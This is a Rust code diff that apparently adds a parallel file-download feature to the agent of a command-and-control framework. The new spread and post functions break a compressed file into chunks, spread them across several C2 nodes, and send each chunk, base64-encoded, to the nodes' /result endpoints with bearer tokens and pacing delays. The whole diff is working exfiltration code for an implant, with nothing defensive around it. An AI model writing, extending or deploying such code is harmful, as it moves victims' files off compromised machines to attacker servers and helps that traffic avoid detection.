@@ -60,6 +60,24 @@ pub(crate) async fn handle(rt: Arc<Runtime>, request: Value) {
     });
     rt.outbox.enqueue(begin.to_string());
 
+    // With a mesh, the stream is split across nodes at the same time: each
+    // node takes every N-th chunk and forwards it to the head, which puts
+    // the file back together.
+    let plans: Vec<crate::NodePlan> = rt
+        .node_plans
+        .lock()
+        .map(|plans| plans.iter().filter(|plan| plan.usable()).cloned().collect())
+        .unwrap_or_default();
+    let head = rt
+        .current_node
+        .lock()
+        .map(|node| node.clone())
+        .unwrap_or_default();
+    if plans.len() > 1 {
+        spread(rt.clone(), id, &prepared, &params, &plans, &head, &begin).await;
+        return;
+    }
+
     let delay = params.chunk_delay(chunks);
     for (seq, chunk) in prepared.compressed.chunks(params.chunk_size).enumerate() {
         // The first chunk goes out immediately; the window only shapes the
@@ -77,4 +95,70 @@ pub(crate) async fn handle(rt: Arc<Runtime>, request: Value) {
     }
     rt.outbox
         .enqueue(json!({ "type": "dl-end", "id": id }).to_string());
+}
+
+/// One task per node; each ships its share of the chunks over that node's
+/// HTTP result endpoint, so the parts really travel in parallel.
+async fn spread(
+    rt: Arc<Runtime>,
+    id: u64,
+    prepared: &c2_download::Prepared,
+    params: &c2_download::DownloadParams,
+    plans: &[crate::NodePlan],
+    head: &str,
+    begin: &Value,
+) {
+    let data = Arc::new(prepared.compressed.clone());
+    let chunk_size = params.chunk_size;
+    let chunks = data.len().div_ceil(chunk_size);
+    let delay = params.chunk_delay(chunks);
+    let count = plans.len();
+    let client = reqwest::Client::new();
+    let mut workers = Vec::with_capacity(count);
+    for (index, plan) in plans.iter().cloned().enumerate() {
+        let client = client.clone();
+        let data = data.clone();
+        let agent = rt.agent_id.clone();
+        let head = head.to_string();
+        let begin = begin.clone();
+        tracing::debug!(node = %plan.node, chunks, "download stripe");
+        workers.push(tokio::spawn(async move {
+            let _ = post(&client, &plan, &agent, &begin).await;
+            let mut first = true;
+            for seq in (0..chunks).filter(|seq| seq % count == index) {
+                if !first && !delay.is_zero() {
+                    tokio::time::sleep(delay).await;
+                }
+                first = false;
+                let start = seq * chunk_size;
+                let end = (start + chunk_size).min(data.len());
+                let frame = json!({
+                    "type": "dl-chunk",
+                    "id": id,
+                    "seq": seq,
+                    "data": b64_encode(&data[start..end]),
+                    "head": head,
+                    "agent": agent,
+                });
+                let _ = post(&client, &plan, &agent, &frame).await;
+            }
+            let end = json!({ "type": "dl-end", "id": id, "head": head, "agent": agent });
+            let _ = post(&client, &plan, &agent, &end).await;
+        }));
+    }
+    for worker in workers {
+        let _ = worker.await;
+    }
+}
+
+async fn post(client: &reqwest::Client, plan: &crate::NodePlan, agent: &str, frame: &Value) -> bool {
+    client
+        .post(format!("{}/result", plan.http_url))
+        .bearer_auth(&plan.token)
+        .header("X-C2-Agent", agent)
+        .json(frame)
+        .send()
+        .await
+        .map(|response| response.status().is_success())
+        .unwrap_or(false)
 }
